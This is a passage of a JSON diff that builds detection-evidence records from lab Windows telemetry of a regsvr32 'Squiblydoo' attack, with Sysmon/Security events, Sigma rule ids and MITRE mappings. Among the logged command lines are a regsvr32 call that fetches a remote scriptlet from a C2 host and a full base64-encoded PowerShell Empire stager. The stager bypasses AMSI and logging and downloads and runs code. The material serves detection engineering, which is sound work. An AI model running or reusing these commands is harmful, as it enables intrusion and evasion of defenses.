+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "raw_record_ref": "jsonl:line:1213",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 3,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:27:58.011Z",
+              "UtcTime": "2020-07-22 03:27:54.831"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:1284",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "3",
+              "timestamp": "2020-07-22T03:28:04.036000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "source_ip": "172.18.39.5",
+              "source_port": 50255,
+              "destination_ip": "10.10.10.5",
+              "destination_port": 80,
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "raw_record_ref": "jsonl:line:1284",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 3,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:28:04.036Z",
+              "UtcTime": "2020-07-22 03:28:00.247"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:1323",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "3",
+              "timestamp": "2020-07-22T03:28:09.056000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "source_ip": "172.18.39.5",
+              "source_port": 50256,
+              "destination_ip": "10.10.10.5",
+              "destination_port": 80,
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "raw_record_ref": "jsonl:line:1323",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 3,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:28:09.056Z",
+              "UtcTime": "2020-07-22 03:28:05.401"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:1363",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "3",
+              "timestamp": "2020-07-22T03:28:13.084000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "source_ip": "172.18.39.5",
+              "source_port": 50258,
+              "destination_ip": "10.10.10.5",
+              "destination_port": 80,
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "raw_record_ref": "jsonl:line:1363",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 3,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:28:13.084Z",
+              "UtcTime": "2020-07-22 03:28:10.513"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:1401",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "3",
+              "timestamp": "2020-07-22T03:28:19.115000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "source_ip": "172.18.39.5",
+              "source_port": 50259,
+              "destination_ip": "10.10.10.5",
+              "destination_port": 80,
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "raw_record_ref": "jsonl:line:1401",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 3,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:28:19.115Z",
+              "UtcTime": "2020-07-22 03:28:15.624"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:1437",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "3",
+              "timestamp": "2020-07-22T03:28:24.161000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "source_ip": "172.18.39.5",
+              "source_port": 50260,
+              "destination_ip": "10.10.10.5",
+              "destination_port": 80,
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "raw_record_ref": "jsonl:line:1437",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 3,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:28:24.161Z",
+              "UtcTime": "2020-07-22 03:28:20.745"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:2154",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "3",
+              "timestamp": "2020-07-22T03:28:28.429000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "source_ip": "172.18.39.5",
+              "source_port": 50261,
+              "destination_ip": "10.10.10.5",
+              "destination_port": 80,
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "raw_record_ref": "jsonl:line:2154",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 3,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:28:28.429Z",
+              "UtcTime": "2020-07-22 03:28:25.845"
+            },
+            "evidence_layer": "observed_telemetry"
+          }
+        ]
+      }
+    },
+    {
+      "chunk_id": "retrieval-chunk--a62bce534cb5dd176af7568eb96793f63ac9b5c388720aff8a5024915c19f408",
+      "chunk_type": "evidence",
+      "scenario_id": "regsvr32-c2",
+      "title": "powershell.exe created regsvr32.exe; Security/Sysmon observations describe one creation.",
+      "content": "Evidence creation-process-1356a3e1f91322ca. Type: process_creation. Summary: powershell.exe created regsvr32.exe; Security/Sysmon observations describe one creation. Status: observed. Observations: provider=Microsoft-Windows-Security-Auditing, event_id=4688, timestamp=2020-07-22T03:27:53.590000Z; provider=Microsoft-Windows-Sysmon, event_id=1, timestamp=2020-07-22T03:27:53.548000Z.",
+      "status": "observed",
+      "source": {
+        "artifact_type": "scenario_ground_truth",
+        "object_type": "evidence",
+        "object_id": "creation-process-1356a3e1f91322ca",
+        "json_pointer": "/evidence/0"
+      },
+      "entity_ids": [
+        "external-parent-f4ce0cf17a05c444",
+        "process-1356a3e1f91322ca"
+      ],
+      "fact_ids": [
+        "created-process-1356a3e1f91322ca"
+      ],
+      "relationship_ids": [
+        "spawn-process-1356a3e1f91322ca"
+      ],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "sigma_rule_ids": [
+        "2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+        "ab37a6ec-6068-432b-a64e-2c7bf95b1d22"
+      ],
+      "mitre_external_ids": [
+        "T1218.010"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        }
+      ],
+      "queryable_dimensions": [
+        "entity",
+        "evidence",
+        "fact",
+        "mitre_technique",
+        "provenance",
+        "relationship",
+        "sigma_rule"
+      ],
+      "metadata": {
+        "source_object": {
+          "evidence_id": "creation-process-1356a3e1f91322ca",
+          "evidence_type": "process_creation",
+          "summary": "powershell.exe created regsvr32.exe; Security/Sysmon observations describe one creation.",
+          "status": "observed",
+          "observations": [
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:97",
+              "provider": "Microsoft-Windows-Sysmon",
+              "event_id": "1",
+              "timestamp": "2020-07-22T03:27:53.548000Z"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:219",
+              "provider": "Microsoft-Windows-Security-Auditing",
+              "event_id": "4688",
+              "timestamp": "2020-07-22T03:27:53.590000Z"
+            }
+          ],
+          "source_references": [
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:97"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:219"
+            }
+          ]
+        },
+        "evidence_layer": "observed_telemetry",
+        "source_observations": [
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:219",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "4688",
+              "timestamp": "2020-07-22T03:27:53.590000Z",
+              "channel": "Security",
+              "provider": "Microsoft-Windows-Security-Auditing",
+              "host": "WORKSTATION5.mordor.local",
+              "subject_user": "pgustavo",
+              "process_name": "C:\\Windows\\System32\\regsvr32.exe",
+              "process_id": "0x24a8",
+              "parent_process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "parent_process_id": "0x21c8",
+              "command_line": "\"C:\\windows\\system32\\regsvr32.exe\" /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll",
+              "raw_record_ref": "jsonl:line:219",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 4688,
+              "SourceName": "Microsoft-Windows-Security-Auditing",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:27:53.590Z"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:97",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "1",
+              "timestamp": "2020-07-22T03:27:53.548000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "process_name": "C:\\Windows\\System32\\regsvr32.exe",
+              "process_id": "9384",
+              "process_guid": "{b59756a9-b238-5f17-5207-000000000400}",
+              "parent_process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "parent_process_id": "8648",
+              "parent_process_guid": "{b59756a9-89dc-5f17-1006-000000000400}",
+              "command_line": "\"C:\\windows\\system32\\regsvr32.exe\" /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll",
+              "parent_command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" ",
+              "raw_record_ref": "jsonl:line:97",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 1,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:27:53.548Z",
+              "UtcTime": "2020-07-22 03:27:52.809",
+              "OriginalFileName": "REGSVR32.EXE"
+            },
+            "evidence_layer": "observed_telemetry"
+          }
+        ]
+      }
+    },
+    {
+      "chunk_id": "retrieval-chunk--6477dd1897ae50c72c716cf6a42509c23e969434ef7e5563af680664d57ab026",
+      "chunk_type": "evidence",
+      "scenario_id": "regsvr32-c2",
+      "title": "regsvr32.exe created powershell.exe; Security/Sysmon observations describe one creation.",
+      "content": "Evidence creation-process-1a7b3c442952cc5a. Type: process_creation. Summary: regsvr32.exe created powershell.exe; Security/Sysmon observations describe one creation. Status: observed. Observations: provider=Microsoft-Windows-Security-Auditing, event_id=4688, timestamp=2020-07-22T03:27:54.620000Z; provider=Microsoft-Windows-Sysmon, event_id=1, timestamp=2020-07-22T03:27:54.604000Z.",
+      "status": "observed",
+      "source": {
+        "artifact_type": "scenario_ground_truth",
+        "object_type": "evidence",
+        "object_id": "creation-process-1a7b3c442952cc5a",
+        "json_pointer": "/evidence/1"
+      },
+      "entity_ids": [
+        "process-1a7b3c442952cc5a"
+      ],
+      "fact_ids": [
+        "created-process-1a7b3c442952cc5a"
+      ],
+      "relationship_ids": [
+        "spawn-process-1a7b3c442952cc5a"
+      ],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "sigma_rule_ids": [
+        "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca"
+      ],
+      "mitre_external_ids": [
+        "T1218.010"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "queryable_dimensions": [
+        "entity",
+        "evidence",
+        "fact",
+        "mitre_technique",
+        "provenance",
+        "relationship",
+        "sigma_rule"
+      ],
+      "metadata": {
+        "source_object": {
+          "evidence_id": "creation-process-1a7b3c442952cc5a",
+          "evidence_type": "process_creation",
+          "summary": "regsvr32.exe created powershell.exe; Security/Sysmon observations describe one creation.",
+          "status": "observed",
+          "observations": [
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:224",
+              "provider": "Microsoft-Windows-Sysmon",
+              "event_id": "1",
+              "timestamp": "2020-07-22T03:27:54.604000Z"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:283",
+              "provider": "Microsoft-Windows-Security-Auditing",
+              "event_id": "4688",
+              "timestamp": "2020-07-22T03:27:54.620000Z"
+            }
+          ],
+          "source_references": [
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:224"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:283"
+            }
+          ]
+        },
+        "evidence_layer": "observed_telemetry",
+        "source_observations": [
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:224",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "1",
+              "timestamp": "2020-07-22T03:27:54.604000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "parent_process_name": "C:\\Windows\\System32\\regsvr32.exe",
+              "parent_process_id": "9384",
+              "parent_process_guid": "{b59756a9-b238-5f17-5207-000000000400}",
+              "command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBFAHIAcwBJAG8ATgBUAGEAQgBMAGUALgBQAFMAVgBFAFIAUwBJAE8AbgAuAE0AQQBKAG8AUgAgAC0ARwBlACAAMwApAHsAJAA1ADcAYQBmADAAPQBbAHIAZQBGAF0ALgBBAHMAUwBFAE0AQgBsAFkALgBHAEUAdABUAHkAUABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZwBlAG0AZQBuAHQALgBBAHUAdABvAG0AYQB0AGkAbwBuAC4AVQB0AGkAbABzACcAKQAuACIARwBFAFQARgBJAGUAYABMAGQAIgAoACcAYwBhAGMAaABlAGQARwByAG8AdQBwAFAAbwBsAGkAYwB5AFMAZQB0AHQAaQBuAGcAcwAnACwAJwBOACcAKwAnAG8AbgBQAHUAYgBsAGkAYwAsAFMAdABhAHQAaQBjACcAKQA7AEkAZgAoACQANQA3AGEAZgAwACkAewAkADQAOABhAGMANgA9ACQANQA3AEEAZgAwAC4ARwBFAHQAVgBhAEwAdQBlACgAJABuAHUATABsACkAOwBJAGYAKAAkADQAOABBAGMANgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdACkAewAkADQAOABBAGMANgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdAFsAJwBFAG4AYQBiAGwAZQBTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAwADsAJAA0ADgAQQBjADYAWwAnAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcAXQBbACcARQBuAGEAYgBsAGUAUwBjAHIAaQBwAHQAQgBsAG8AYwBrAEkAbgB2AG8AYwBhAHQAaQBvAG4ATABvAGcAZwBpAG4AZwAnAF0APQAwAH0AJAB2AGEATAA9AFsAQwBvAGwATABFAEMAVABpAE8ATgBzAC4ARwBlAE4ARQByAGkAYwAuAEQAaQBjAFQAaQBPAG4AYQByAFkAWwBzAHQAUgBpAE4ARwAsAFMAWQBTAFQAZQBNAC4ATwBCAGoAZQBjAHQAXQBdADoAOgBuAEUAVwAoACkAOwAkAFYAQQBMAC4AQQBEAEQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcALAAwACkAOwAkAHYAYQBMAC4AQQBkAGQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAbABvAGMAawBJAG4AdgBvAGMAYQB0AGkAbwBuAEwAbwBnAGcAaQBuAGcAJwAsADAAKQA7ACQANAA4AEEAYwA2AFsAJwBIAEsARQBZAF8ATABPAEMAQQBMAF8ATQBBAEMASABJAE4ARQBcAFMAbwBmAHQAdwBhAHIAZQBcAFAAbwBsAGkAYwBpAGUAcwBcAE0AaQBjAHIAbwBzAG8AZgB0AFwAVwBpAG4AZABvAHcAcwBcAFAAbwB3AGUAcgBTAGgAZQBsAGwAXABTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAkAFYAQQBsAH0ARQBMAHMAZQB7AFsAUwBDAFIASQBwAHQAQgBsAE8AYwBLAF0ALgAiAEcAZQB0AEYAaQBlAGAATABkACIAKAAnAHMAaQBnAG4AYQB0AHUAcgBlAHMAJwAsACcATgAnACsAJwBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAGUAdABWAEEATABVAEUAKAAkAE4AdQBsAEwALAAoAE4ARQBXAC0ATwBCAEoARQBDAFQAIABDAG8ATABsAGUAYwB0AEkATwBuAFMALgBHAEUATgBFAFIAaQBDAC4ASABBAHMAaABTAEUAdABbAFMAdAByAEkATgBHAF0AKQApAH0AJABSAEUAZgA9AFsAUgBFAGYAXQAuAEEAUwBzAGUAbQBCAGwAeQAuAEcAZQB0AFQAWQBQAEUAKAAnAFMAeQBzAHQAZQBtAC4ATQBhAG4AYQBnAGUAbQBlAG4AdAAuAEEAdQB0AG8AbQBhAHQAaQBvAG4ALgBBAG0AcwBpACcAKwAnAFUAdABpAGwAcwAnACkAOwAkAFIAZQBGAC4ARwBlAHQARgBJAGUATABEACgAJwBhAG0AcwBpAEkAbgBpAHQARgAnACsAJwBhAGkAbABlAGQAJwAsACcATgBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAGUAVABWAEEAbAB1AGUAKAAkAG4AdQBMAGwALAAkAHQAcgBVAGUAKQA7AH0AOwBbAFMAWQBTAFQARQBNAC4ATgBlAFQALgBTAEUAUgB2AGkAYwBFAFAAbwBJAG4AVABNAEEAbgBBAGcARQBSAF0AOgA6AEUAWABQAEUAQwBUADEAMAAwAEMAbwBOAFQASQBuAHUARQA9ADAAOwAkAGEAOQA0ADgANgA9AE4AZQB3AC0ATwBiAEoARQBDAFQAIABTAHkAcwBUAEUAbQAuAE4ARQB0AC4AVwBlAGIAQwBsAEkARQBOAHQAOwAkAHUAPQAnAE0AbwB6AGkAbABsAGEALwA1AC4AMAAgACgAVwBpAG4AZABvAHcAcwAgAE4AVAAgADYALgAxADsAIABXAE8AVwA2ADQAOwAgAFQAcgBpAGQAZQBuAHQALwA3AC4AMAA7ACAAcgB2ADoAMQAxAC4AMAApACAAbABpAGsAZQAgAEcAZQBjAGsAbwAnADsAJABzAGUAcgA9ACQAKABbAFQARQB4AFQALgBFAG4AQwBPAGQAaQBuAGcAXQA6ADoAVQBOAEkAQwBvAGQARQAuAEcARQBUAFMAdAByAGkATgBHACgAWwBDAG8ATgBWAGUAUgB0AF0AOgA6AEYAUgBvAE0AQgBBAFMAZQA2ADQAUwB0AFIAaQBOAEcAKAAnAGEAQQBCADAAQQBIAFEAQQBjAEEAQQA2AEEAQwA4AEEATAB3AEEAeABBAEQAQQBBAEwAZwBBAHgAQQBEAEEAQQBMAGcAQQB4AEEARABBAEEATABnAEEAMQBBAEQAbwBBAE8AQQBBAHcAQQBBAD0APQAnACkAKQApADsAJAB0AD0AJwAvAGwAbwBnAGkAbgAvAHAAcgBvAGMAZQBzAHMALgBwAGgAcAAnADsAJABBADkANAA4ADYALgBIAGUAYQBkAEUAcgBzAC4AQQBEAGQAKAAnAFUAcwBlAHIALQBBAGcAZQBuAHQAJwAsACQAdQApADsAJABhADkANAA4ADYALgBQAFIATwBYAFkAPQBbAFMAeQBTAHQARQBtAC4ATgBlAFQALgBXAGUAYgBSAGUAUQB1AGUAcwB0AF0AOgA6AEQAZQBGAGEAVQBsAFQAVwBFAEIAUAByAE8AWABZADsAJABhADkANAA4ADYALgBQAFIATwBYAFkALgBDAFIAZQBkAEUATgB0AGkAYQBsAHMAIAA9ACAAWwBTAHkAUwBUAEUAbQAuAE4ARQB0AC4AQwByAGUARABFAE4AdABpAEEAbABDAGEAQwBIAGUAXQA6ADoARABFAGYAYQBVAEwAdABOAGUAdAB3AG8AUgBrAEMAUgBFAEQAZQBOAHQASQBBAGwAcwA7ACQAUwBjAHIAaQBwAHQAOgBQAHIAbwB4AHkAIAA9ACAAJABhADkANAA4ADYALgBQAHIAbwB4AHkAOwAkAEsAPQBbAFMAeQBzAFQARQBtAC4AVABlAFgAVAAuAEUAbgBDAG8ARABpAE4ARwBdADoAOgBBAFMAQwBJAEkALgBHAEUAVABCAFkAdABFAHMAKAAnADkAbABLAE0ATAAlAFQAQwAuAGoAbwA1AEgAQAA6AD8APgAwAG4AdQB2AFcAUwBlACoAYgBGAEkAfQBdAEUAQQAnACkAOwAkAFIAPQB7ACQARAAsACQASwA9ACQAQQByAEcAUwA7ACQAUwA9ADAALgAuADIANQA1ADsAMAAuAC4AMgA1ADUAfAAlAHsAJABKAD0AKAAkAEoAKwAkAFMAWwAkAF8AXQArACQASwBbACQAXwAlACQASwAuAEMAbwBVAE4AVABdACkAJQAyADUANgA7ACQAUwBbACQAXwBdACwAJABTAFsAJABKAF0APQAkAFMAWwAkAEoAXQAsACQAUwBbACQAXwBdAH0AOwAkAEQAfAAlAHsAJABJAD0AKAAkAEkAKwAxACkAJQAyADUANgA7ACQASAA9ACgAJABIACsAJABTAFsAJABJAF0AKQAlADIANQA2ADsAJABTAFsAJABJAF0ALAAkAFMAWwAkAEgAXQA9ACQAUwBbACQASABdACwAJABTAFsAJABJAF0AOwAkAF8ALQBiAFgAbwBSACQAUwBbACgAJABTAFsAJABJAF0AKwAkAFMAWwAkAEgAXQApACUAMgA1ADYAXQB9AH0AOwAkAEEAOQA0ADgANgAuAEgARQBBAEQAZQBSAHMALgBBAGQAZAAoACIAQwBvAG8AawBpAGUAIgAsACIASABDAHAATwBBAGMAbQBHAGQASQBPAEsAZwA9AGsAaABlAFQAegBZAGsAYgAyAFoATABJAEoAaQB0AGMANwBaAFgAbAA0AHgAeABzAHkAaABjAD0AIgApADsAJABkAGEAdABBAD0AJABhADkANAA4ADYALgBEAE8AdwBOAGwAbwBhAGQARABhAHQAQQAoACQAcwBlAFIAKwAkAFQAKQA7ACQASQB2AD0AJABEAEEAVABhAFsAMAAuAC4AMwBdADsAJABEAGEAVABhAD0AJABEAEEAVABhAFsANAAuAC4AJABkAGEAdABBAC4AbABFAG4ARwB0AGgAXQA7AC0AagBPAGkAbgBbAEMASABhAFIAWwBdAF0AKAAmACAAJABSACAAJABEAEEAdABhACAAKAAkAEkAVgArACQASwApACkAfABJAEUAWAA=",
+              "parent_command_line": "\"C:\\windows\\system32\\regsvr32.exe\" /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll",
+              "raw_record_ref": "jsonl:line:224",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 1,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:27:54.604Z",
+              "UtcTime": "2020-07-22 03:27:53.065",
+              "OriginalFileName": "PowerShell.EXE"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:283",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "4688",
+              "timestamp": "2020-07-22T03:27:54.620000Z",
+              "channel": "Security",
+              "provider": "Microsoft-Windows-Security-Auditing",
+              "host": "WORKSTATION5.mordor.local",
+              "subject_user": "pgustavo",
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "0x2374",
+              "parent_process_name": "C:\\Windows\\System32\\regsvr32.exe",
+              "parent_process_id": "0x24a8",
